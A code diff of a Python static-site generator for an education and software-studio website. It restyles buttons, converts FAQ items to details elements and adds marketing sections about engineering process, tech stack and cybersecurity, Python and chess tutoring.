+          </div>
+
+          <div class="subblock">
+            <h3 class="subblock-title">How engineering engagements run</h3>
+            <div class="rhythm-strip">
+              <div class="rhythm-step">
+                <strong>1. Scope &amp; Threat Model</strong>
+                <span>Clarify requirements, bottlenecks, edge cases, and security risks before writing code.</span>
+              </div>
+              <div class="rhythm-step">
+                <strong>2. Clean Architecture</strong>
+                <span>Design maintainable data models, API contracts, and clear milestones upfront.</span>
+              </div>
+              <div class="rhythm-step">
+                <strong>3. Build &amp; Harden</strong>
+                <span>Iterative delivery with automated tests, validation guards, and least-privilege defaults.</span>
+              </div>
+              <div class="rhythm-step">
+                <strong>4. Documented Handover</strong>
+                <span>Ship clean docs, runbooks, and reliable deployments your team can maintain easily.</span>
+              </div>
+            </div>
+
+            <div class="stack-strip" aria-label="Core engineering technologies">
+              <span class="stack-pill">Python</span>
+              <span class="stack-pill">FastAPI</span>
+              <span class="stack-pill">Django</span>
+              <span class="stack-pill">Node.js / NestJS</span>
+              <span class="stack-pill">PostgreSQL</span>
+              <span class="stack-pill">MySQL</span>
+              <span class="stack-pill">SQLite</span>
+              <span class="stack-pill">MongoDB</span>
+              <span class="stack-pill">Docker</span>
+              <span class="stack-pill">Linux</span>
+            </div>
+          </div>
+
+          <div class="callout-bar">
+            <div>
+              <h3>Planning a backend build, API, or EdTech platform?</h3>
+              <p>Work directly with Adewale—remote worldwide across UK, EU, US/Canada, and West African timezones.</p>
+            </div>
+            <div style="display:flex; gap:12px; flex-wrap:wrap;">
+              <a class="btn btn-primary" href="contact.html?topic=software">Discuss Your Project</a>
+              <a class="btn btn-secondary" href="software.html">Full Studio Page</a>
+            </div>
+          </div>
         </div>
       </div>
     </section>"""
     return _render_page(
         slug="index.html",
-        title="Logicbase | 1-to-1 Hands-On Cybersecurity, Python Coaching & Software Studio",
-        description="Worldwide 1-to-1 lab-first Cybersecurity, Python for Data Analysis, Backend Engineering, ISC2 CC Prep & Chess coaching plus custom software engineering.",
+        title="Logicbase | 1-to-1 Tech Academy & Software Engineering Studio",
+        description="Learn Cybersecurity, Python for Data Analysis, Backend APIs & Chess 1-to-1—or hire Logicbase for secure backend systems, APIs, cloud & EdTech engineering.",
         body_html=body,
         schemas=schemas,
     )
@@ -462,8 +583,8 @@ def page_cybersecurity() -> str:
         <h1>Cybersecurity, Networking &amp; Linux — Built Around Real Labs</h1>
         <p class="lede">Start from absolute zero (or skip proven fundamentals) and progress through a structured, offline-first curriculum of 114 labs—culminating in 1 of 7 job-aligned specialisations and an end-to-end capstone portfolio.</p>
         <div class="cta">
-          <a class="btn btn-orange" href="contact.html?topic=cyber">Book 45-Min Hands-On Trial</a>
-          <a class="btn btn-primary" href="track-selector.html">Take 2-Min Track Matcher</a>
+          <a class="btn btn-primary" href="contact.html?topic=cyber">Book 45-Min Hands-On Trial</a>
+          <a class="btn btn-secondary" href="track-selector.html">Take 2-Min Track Matcher</a>
           <a class="btn btn-ghost" href="downloads/00_Roadmaps_Overview.pdf" target="_blank" rel="noopener">Download Roadmap PDF</a>
         </div>
       </div>
@@ -561,8 +682,8 @@ def page_cybersecurity() -> str:
           <p>Download the complete PDF roadmaps below, or ask for a tailored local (NGN) or international (USD / GBP) schedule during your 45-minute trial call.</p>
           <div class="cta" style="justify-content:center;">
             <a class="btn btn-primary" href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">Programme &amp; Pricing PDF</a>
-            <a class="btn btn-ghost" href="downloads/00_Roadmaps_Overview.pdf" target="_blank" rel="noopener">8-Track Branching PDF</a>
-            <a class="btn btn-orange" href="track-selector.html">Find Your Track Online &rarr;</a>
+            <a class="btn btn-secondary" href="downloads/00_Roadmaps_Overview.pdf" target="_blank" rel="noopener">8-Track Branching PDF</a>
+            <a class="btn btn-ghost" href="track-selector.html">Find Your Track Online &rarr;</a>
           </div>
         </div>
       </div>
@@ -571,50 +692,50 @@ def page_cybersecurity() -> str:
     <section class="section">
       <div class="container">
         <div class="section-header reveal">
-          <p class="eyebrow eyebrow-orange">Frequently Asked Questions</p>
+          <p class="eyebrow eyebrow-warm">Frequently Asked Questions</p>
           <h2>Everything prospective learners &amp; parents ask</h2>
         </div>
 
         <div class="faq-list reveal">
-          <div class="faq-item">
-            <button type="button" class="faq-trigger" aria-expanded="false" aria-controls="faq-a1">
+          <details class="faq-item">
+            <summary class="faq-trigger">
               <span>Do I need prior coding or IT experience before starting?</span>
-              <span class="faq-icon" aria-hidden="true">+</span>
-            </button>
-            <div class="faq-panel" id="faq-a1" hidden>
+              <span class="faq-icon" aria-hidden="true"></span>
+            </summary>
+            <div class="faq-details-body">
               No. Module M00 starts from hardware, binary/hex, file headers, and setting up your workstation together live on screen share. If you already hold IT or networking fundamentals, we verify what you know during your trial and let you skip redundant foundation modules.
             </div>
-          </div>
+          </details>
 
-          <div class="faq-item">
-            <button type="button" class="faq-trigger" aria-expanded="false" aria-controls="faq-a2">
+          <details class="faq-item">
+            <summary class="faq-trigger">
               <span>Do I have to pay extra monthly fees for TryHackMe, Hack The Box, or cloud sandboxes?</span>
-              <span class="faq-icon" aria-hidden="true">+</span>
-            </button>
-            <div class="faq-panel" id="faq-a2" hidden>
+              <span class="faq-icon" aria-hidden="true"></span>
+            </summary>
+            <div class="faq-details-body">
               Never. Every lab runs 100% locally and for free on your laptop using Kali Linux (WSL2/VM), Wireshark, Cisco Packet Tracer, OpenSSL, Python, and Logicbase's custom offline packet captures, logs, SQLite databases, and Mini-SIEM.
             </div>
-          </div>
+          </details>
 
-          <div class="faq-item">
-            <button type="button" class="faq-trigger" aria-expanded="false" aria-controls="faq-a3">
+          <details class="faq-item">
+            <summary class="faq-trigger">
               <span>What laptop specifications are recommended?</span>
-              <span class="faq-icon" aria-hidden="true">+</span>
-            </button>
-            <div class="faq-panel" id="faq-a3" hidden>
+              <span class="faq-icon" aria-hidden="true"></span>
+            </summary>
+            <div class="faq-details-body">
               Any 64-bit Windows 10/11, macOS, or Linux laptop with Core i5 / Ryzen 5 (or Apple Silicon), <strong>8 GB+ RAM</strong> (16 GB comfortable), and ~80 GB free SSD space. For the 45-minute trial lesson, zero downloads or installs are needed—it runs straight in your browser.
             </div>
-          </div>
+          </details>
 
-          <div class="faq-item">
-            <button type="button" class="faq-trigger" aria-expanded="false" aria-controls="faq-a4">
+          <details class="faq-item">
+            <summary class="faq-trigger">
               <span>Do you offer group classes, or is everything strictly 1-to-1?</span>
-              <span class="faq-icon" aria-hidden="true">+</span>
-            </button>
-            <div class="faq-panel" id="faq-a4" hidden>
+              <span class="faq-icon" aria-hidden="true"></span>
+            </summary>
+            <div class="faq-details-body">
               Everything is strictly 1-to-1 over live webcam and two-way screen share. That lets us slow down on tricky lab steps, debug your actual setup live, and tailor pacing around work, school, or exam deadlines.
             </div>
-          </div>
+          </details>
         </div>
       </div>
     </section>"""
@@ -653,8 +774,8 @@ def page_isc2_cc() -> str:
         <h1>ISC2 Certified in Cybersecurity (CC) — Through Live Labs</h1>
         <p class="lede">Stop memorising flashcards you forget a week later. Follow a targeted <strong>23-session 1-to-1 path</strong> cherry-picked from our practitioner curriculum to hit every single official ISC2 CC domain hands-on—taught by an ISC2 CC certified engineer.</p>
         <div class="cta">
-          <a class="btn btn-orange" href="contact.html?topic=isc2">Book 45-Min Trial &amp; Baseline Check</a>
-          <a class="btn btn-primary" href="downloads/09_ISC2_CC_Exam_Prep_Path.pdf" target="_blank" rel="noopener">Download 23-Session Syllabus PDF</a>
+          <a class="btn btn-primary" href="contact.html?topic=isc2">Book 45-Min Trial &amp; Baseline Check</a>
+          <a class="btn btn-secondary" href="downloads/09_ISC2_CC_Exam_Prep_Path.pdf" target="_blank" rel="noopener">Download 23-Session Syllabus PDF</a>
         </div>
       </div>
     </section>
@@ -731,8 +852,8 @@ def page_isc2_cc() -> str:
           <h4>Exam-Day Blueprint + Next Step</h4>
           <p>Official exam format: <strong>100 multiple-choice questions &middot; 2 hours &middot; linear navigation (no going back) &middot; 700/1000 passing score</strong>. Download the complete printable path or book your 45-minute trial to check whether you need the 23-session or 30-session start.</p>
           <div class="cta" style="justify-content:center;">
-            <a class="btn btn-primary" href="downloads/09_ISC2_CC_Exam_Prep_Path.pdf" target="_blank" rel="noopener">Download ISC2 CC PDF Syllabus</a>
-            <a class="btn btn-orange" href="contact.html?topic=isc2">Book 45-Min Trial Session</a>
+            <a class="btn btn-primary" href="contact.html?topic=isc2">Book 45-Min Trial Session</a>
+            <a class="btn btn-secondary" href="downloads/09_ISC2_CC_Exam_Prep_Path.pdf" target="_blank" rel="noopener">Download ISC2 CC PDF Syllabus</a>
           </div>
         </div>
       </div>
@@ -773,8 +894,8 @@ def page_python() -> str:
         <h1>Python, Data Analysis &amp; Backend Engineering — Through Live Coding</h1>
         <p class="lede">Stop trapping yourself in passive video tutorials. Watch live Python code written, broken, and debugged in real time—then share your screen to solve messy real-world datasets, document your functions cleanly (PEP 257), and push every project to GitHub from Session 1.</p>
         <div class="cta">
-          <a class="btn btn-orange" href="contact.html?topic=python">Book Free 45-Min Python Trial</a>
-          <a class="btn btn-primary" href="downloads/LogicBase_Python_1to1_Programme_Guide.pdf" target="_blank" rel="noopener">Programme &amp; Tuition PDF</a>
+          <a class="btn btn-primary" href="contact.html?topic=python">Book Free 45-Min Python Trial</a>
+          <a class="btn btn-secondary" href="downloads/LogicBase_Python_1to1_Programme_Guide.pdf" target="_blank" rel="noopener">Programme &amp; Tuition PDF</a>
           <a class="btn btn-ghost" href="downloads/02_DATA_Python_for_Data_Analysis_and_Automation.pdf" target="_blank" rel="noopener">Data Track Roadmap PDF</a>
         </div>
       </div>
@@ -861,7 +982,7 @@ def page_python() -> str:
           <h4>Need Backend Mentoring Now — Or the Structured Phase 2 Path?</h4>
           <p>Start immediately with <strong>Stage A Shared Core (M00–M03)</strong> or book bespoke <strong>1-to-1 Backend API &amp; Database</strong> sessions tailored to your active app or career transition.</p>
           <div class="cta" style="justify-content:center;">
-            <a class="btn btn-orange" href="contact.html?topic=backend">Book Free 45-Min Backend Trial &rarr;</a>
+            <a class="btn btn-primary" href="contact.html?topic=backend">Book Free 45-Min Backend Trial &rarr;</a>
           </div>
         </div>
       </div>
@@ -870,7 +991,7 @@ def page_python() -> str:
     <section class="section">
       <div class="container">
         <div class="section-header reveal">
-          <p class="eyebrow eyebrow-orange" id="py-tuition-heading">Transparent Pricing &amp; Zero Lock-In</p>
+          <p class="eyebrow eyebrow-warm" id="py-tuition-heading">Transparent Pricing &amp; Zero Lock-In</p>
           <h2>Know Your Exact Tuition Liability Upfront</h2>
           <p class="lede">Billed cleanly at <strong>₦12,000/hr base rate</strong> (<strong>₦18,000</strong> per structured 90-min session) with <strong>5h (₦55,000)</strong> and <strong>10h (₦105,000)</strong> prepaid pack savings up to <strong>12.5%</strong>. International learners may request USD / GBP rates directly.</p>
         </div>
@@ -1182,7 +1303,7 @@ def page_chess() -> str:
         },
         _breadcrumb("Chess & Strategy", "chess-and-strategy.html"),
     ]
-    body = """    <section class="page-hero">
+    body = f"""    <section class="page-hero">
       <div class="container">
         <nav class="breadcrumb" aria-label="Breadcrumb">
           <a href="index.html">Home</a> <span aria-hidden="true">/</span>
@@ -1193,21 +1314,21 @@ def page_chess() -> str:
         <h1>Chess, Board Games &amp; Strategic Thinking</h1>
         <p class="lede">Before building software or defending networks, clear multi-step calculation starts with how you think. One-on-one coaching in Chess, Scrabble, Logic Puzzles, and Young Learner Digital Foundations.</p>
         <div class="cta">
-          <a class="btn btn-orange" href="contact.html?topic=chess">Book a 1-to-1 Chess or Strategy Call</a>
+          <a class="btn btn-primary" href="contact.html?topic=chess">Book a 1-to-1 Chess or Strategy Call</a>
         </div>
       </div>
     </section>
 
-    <section class="section boardgames-section">
+    <section class="section">
       <div class="container">
         <div class="section-header reveal">
-          <p class="eyebrow eyebrow-orange">Strategic Board Games</p>
+          <p class="eyebrow eyebrow-warm">Strategic Board Games</p>
           <h2>Pattern Recognition, Calculation &amp; Calm Under Pressure</h2>
         </div>
 
-        <div class="track-grid reveal">
+        <div class="grid-2 reveal">
           <div class="boardgame-card">
-            <div class="game-icon">♟️</div>
+            <span class="icon-badge warm">{_icon("crown")}</span>
             <h3>Chess Mastery (1-to-1)</h3>
             <p>Build sound opening principles, tactical vision, strategic middlegame plans, and confident endgame technique at your own rating level.</p>
             <ul class="game-benefits">
@@ -1219,7 +1340,7 @@ def page_chess() -> str:
           </div>
 
           <div class="boardgame-card">
-            <div class="game-icon">🎴</div>
+            <span class="icon-badge warm">{_icon("layers")}</span>
             <h3>Scrabble &amp; Strategy Games</h3>
             <p>Sharpen vocabulary, rack management, board geometry, risk-reward evaluation, and quick mental calculation through Scrabble and classic strategy games.</p>
             <ul class="game-benefits">
@@ -1241,9 +1362,9 @@ def page_chess() -> str:
           <p class="lede">Gentle 1-to-1 guidance with visible parent feedback so progress stays clear, pressure-free, and encouraging.</p>
         </div>
 
-        <div class="track-grid reveal">
+        <div class="grid-2 reveal">
           <div class="track-card">
-            <div class="game-icon">💻</div>
+            <span class="icon-badge">{_icon("code")}</span>
             <h3>Computer Skills &amp; Digital Safety</h3>
             <p>Build fluent everyday computer confidence—files, folders, touch typing, safe web research, and responsible digital habits.</p>
             <ul class="feature-benefits">
@@ -1254,7 +1375,7 @@ def page_chess() -> str:
           </div>
 
           <div class="track-card">
-            <div class="game-icon">🐍</div>
+            <span class="icon-badge">{_icon("terminal")}</span>
             <h3>Visual Logic to Python Fundamentals</h3>
             <p>Turn screen time into creation time—start with visual block logic and graduate smoothly to writing real Python mini-projects together.</p>
             <ul class="feature-benefits">
@@ -1265,10 +1386,12 @@ def page_chess() -> str:
           </div>
         </div>
 
-        <div class="education-cta reveal">
-          <h4>Interested in 1-to-1 Chess or Young Learner Lessons?</h4>
-          <p>Sessions run online globally over webcam (or locally by arrangement) with flexible weekly scheduling.</p>
-          <a class="btn btn-accent" href="contact.html?topic=chess">Schedule an Intro Lesson &rarr;</a>
+        <div class="callout-bar reveal">
+          <div>
+            <h4>Interested in 1-to-1 Chess or Young Learner Lessons?</h4>
+            <p>Sessions run online globally over webcam (or locally by arrangement) with flexible weekly scheduling.</p>
+          </div>
+          <a class="btn btn-primary" href="contact.html?topic=chess">Schedule an Intro Lesson &rarr;</a>
         </div>
       </div>
     </section>"""
@@ -1295,7 +1418,7 @@ def page_software() -> str:
         },
         _breadcrumb("Software Studio", "software.html"),
     ]
-    body = """    <section class="page-hero">
+    body = f"""    <section class="page-hero">
       <div class="container">
         <nav class="breadcrumb" aria-label="Breadcrumb">
           <a href="index.html">Home</a> <span aria-hidden="true">/</span> <span>Software Studio</span>
@@ -1305,15 +1428,22 @@ def page_software() -> str:
         <p class="lede">The same engineering rigour behind Logicbase's technical labs goes into every client build: clean architecture, security-first defaults, automated testing, and reliable cloud delivery.</p>
         <div class="cta">
           <a class="btn btn-primary" href="contact.html?topic=software">Discuss Your Project</a>
+          <a class="btn btn-secondary" href="index.html#hire">View Overview</a>
         </div>
       </div>
     </section>
 
-    <section class="section software-section">
+    <section class="section">
       <div class="container">
-        <div class="track-grid reveal">
+        <div class="section-header reveal">
+          <p class="eyebrow">Core Engineering Capabilities</p>
+          <h2>From data layers to hardened production APIs</h2>
+          <p class="lede">Built pragmatically around the tools that best fit your product, budget, and team.</p>
+        </div>
+
+        <div class="grid-2 reveal">
           <div class="track-card">
-            <div class="game-icon">🧱</div>
+            <span class="icon-badge">{_icon("layers")}</span>
             <h3>Web &amp; Backend Engineering</h3>
             <p>Maintainable backend services and responsive web applications engineered for clarity and uptime.</p>
             <ul class="feature-benefits">
@@ -1324,7 +1454,7 @@ def page_software() -> str:
           </div>
 
           <div class="track-card">
-            <div class="game-icon">🔗</div>
+            <span class="icon-badge">{_icon("workflow")}</span>
             <h3>APIs, Automation &amp; Integrations</h3>
             <p>Connect your existing business systems cleanly with automated workflows, webhooks, and custom internal tooling.</p>
             <ul class="feature-benefits">
@@ -1335,7 +1465,7 @@ def page_software() -> str:
           </div>
 
           <div class="track-card">
-            <div class="game-icon">☁️</div>
+            <span class="icon-badge">{_icon("cloud")}</span>
             <h3>Secure Cloud &amp; DevOps</h3>
             <p>Harden infrastructure, CI/CD pipelines, and access controls so deployments stay repeatable and secure.</p>
             <ul class="feature-benefits">
@@ -1346,7 +1476,7 @@ def page_software() -> str:
           </div>
 
           <div class="track-card">
-            <div class="game-icon">📚</div>
+            <span class="icon-badge warm">{_icon("book")}</span>
             <h3>Custom EdTech &amp; Lab Workbenches</h3>
             <p>Purpose-built learning platforms, offline-capable HTML assessment engines, and automated curriculum tooling.</p>
             <ul class="feature-benefits">
@@ -1356,10 +1486,72 @@ def page_software() -> str:
             </ul>
           </div>
         </div>
+      </div>
+    </section>
 
-        <div class="track-cta reveal" style="text-align:center; padding:36px; border-radius:16px; border:2px solid var(--primary);">
-          <h3>Need an engineer who builds with security in mind?</h3>
-          <p class="lede">Share your scope, timeline, or technical bottleneck—I work directly with founders and teams across timezones.</p>
+    <section class="section alt">
+      <div class="container">
+        <div class="section-header reveal">
+          <p class="eyebrow">How We Deliver</p>
+          <h2>Predictable, security-first execution</h2>
+        </div>
+
+        <div class="rhythm-strip reveal">
+          <div class="rhythm-step">
+            <strong>1. Scope &amp; Risks</strong>
+            <span>Align on outcomes, constraints, edge cases, and threat surfaces before writing production code.</span>
+          </div>
+          <div class="rhythm-step">
+            <strong>2. Architecture &amp; Data Design</strong>
+            <span>Select the right SQL or NoSQL model, API contracts, and clean folder boundaries.</span>
+          </div>
+          <div class="rhythm-step">
+            <strong>3. Iterative Build &amp; Testing</strong>
+            <span>Ship working vertical slices with validation guards, auth checks, and automated tests.</span>
+          </div>
+          <div class="rhythm-step">
+            <strong>4. Hardened Deploy &amp; Handover</strong>
+            <span>Clean container setup, environment hygiene, runbooks, and smooth knowledge transfer.</span>
+          </div>
+        </div>
+
+        <div class="subblock reveal">
+          <h3 class="subblock-title">Engagement models</h3>
+          <div class="pillars" style="margin-top:var(--space-5);">
+            <div class="pillar">
+              <h3>Backend &amp; API Engineering</h3>
+              <p>Design and build standalone REST APIs, database migrations, authentication flows, or legacy system refactors.</p>
+            </div>
+            <div class="pillar">
+              <h3>Full-Stack MVP &amp; Internal Tools</h3>
+              <p>Rapid, maintainable web apps, admin panels, and automated Python/Node.js reporting pipelines for founders and teams.</p>
+            </div>
+            <div class="pillar">
+              <h3>Custom EdTech &amp; Assessments</h3>
+              <p>Interactive browser labs, offline-first course bundles, tamper-evident quizzes, and automated verification checkers.</p>
+            </div>
+          </div>
+
+          <div class="stack-strip" aria-label="Core studio stack">
+            <span class="stack-pill">Python</span>
+            <span class="stack-pill">FastAPI</span>
+            <span class="stack-pill">Django</span>
+            <span class="stack-pill">Node.js / NestJS</span>
+            <span class="stack-pill">PostgreSQL</span>
+            <span class="stack-pill">MySQL</span>
+            <span class="stack-pill">SQLite</span>
+            <span class="stack-pill">MongoDB</span>
+            <span class="stack-pill">Docker</span>
+            <span class="stack-pill">Linux</span>
+            <span class="stack-pill">HTML / CSS / JS</span>
+          </div>
+        </div>
+
+        <div class="callout-bar reveal">
+          <div>
+            <h3>Need an engineer who builds with security in mind?</h3>
+            <p>Share your scope, timeline, or technical bottleneck—I work directly with founders and teams across timezones.</p>
+          </div>
           <a class="btn btn-primary" href="contact.html?topic=software">Request a Project Discovery Call</a>
         </div>
       </div>
@@ -1468,9 +1660,9 @@ def page_track_selector() -> str:
           <p class="small" id="runnerUpNote" style="color:var(--muted); margin-top:10px;"></p>
 
           <div style="display:flex; flex-wrap:wrap; gap:10px; margin-top:20px;" class="no-print">
-            <a id="bookMatchBtn" class="btn btn-orange" href="contact.html?topic=cyber">Book 45-Min Trial for This Track &rarr;</a>
-            <a id="whatsappBookBtn" class="btn btn-accent" href="https://wa.me/+2347069032691" target="_blank" rel="noreferrer">WhatsApp Trial Inquiry</a>
-            <a class="btn btn-primary" href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">Programme &amp; Pricing PDF</a>
+            <a id="bookMatchBtn" class="btn btn-primary" href="contact.html?topic=cyber">Book 45-Min Trial for This Track &rarr;</a>
+            <a id="whatsappBookBtn" class="btn btn-secondary" href="https://wa.me/+2347069032691" target="_blank" rel="noreferrer">WhatsApp Trial Inquiry</a>
+            <a class="btn btn-secondary" href="downloads/LogicBase_1to1_Programme_and_Pricing_Guide.pdf" target="_blank" rel="noopener">Programme &amp; Pricing PDF</a>
             <button type="button" class="btn btn-ghost" onclick="copyTrackResult()">Copy Summary</button>
             <button type="button" class="btn btn-ghost" onclick="window.print()">Print / Save PDF</button>
           </div>
@@ -1798,8 +1990,8 @@ def page_about() -> str:
           <p>Today, holding the <strong>ISC2 Certified in Cybersecurity (CC)</strong> credential alongside hands-on software engineering across Python (Pandas, FastAPI, Django), Node.js, and SQL/NoSQL databases, he brings that exact lab-first craft to learners globally: beginners starting from scratch, professionals pivoting into Data Analysis or Cybersecurity, and university students building backend skills.</p>
           <div class="cta">
             <a class="btn btn-primary" href="cybersecurity.html">Explore Cybersecurity Labs</a>
-            <a class="btn btn-accent" href="python.html">Python &amp; Data Academy</a>
-            <a class="btn btn-orange" href="contact.html">Book a Trial or Project Call</a>
+            <a class="btn btn-secondary" href="python.html">Python &amp; Data Academy</a>
+            <a class="btn btn-ghost" href="contact.html">Book a Trial or Project Call</a>
           </div>
         </div>
       </div>
@@ -1988,15 +2180,15 @@ def page_contact() -> str:
 def page_404() -> str:
     body = """    <section class="page-hero">
       <div class="container" style="text-align:center; padding: 36px 0;">
-        <p class="eyebrow eyebrow-orange">404 &middot; Page Not Found</p>
+        <p class="eyebrow eyebrow-warm">404 &middot; Page Not Found</p>
         <h1>This route does not exist</h1>
         <p class="lede">The page may have moved during our upgrade to a multi-page academy layout.</p>
         <div class="cta" style="justify-content:center;">
           <a class="btn btn-primary" href="index.html">Back to Home</a>
-          <a class="btn btn-ghost" href="python.html">Python &amp; Data Academy</a>
-          <a class="btn btn-ghost" href="cybersecurity.html">Cybersecurity Academy</a>
+          <a class="btn btn-secondary" href="python.html">Python &amp; Data Academy</a>
+          <a class="btn btn-secondary" href="cybersecurity.html">Cybersecurity Academy</a>
           <a class="btn btn-ghost" href="track-selector.html">Track Matcher</a>
-          <a class="btn btn-orange" href="contact.html">Contact Us</a>
+          <a class="btn btn-ghost" href="contact.html">Contact Us</a>
         </div>
       </div>
     </section>"""
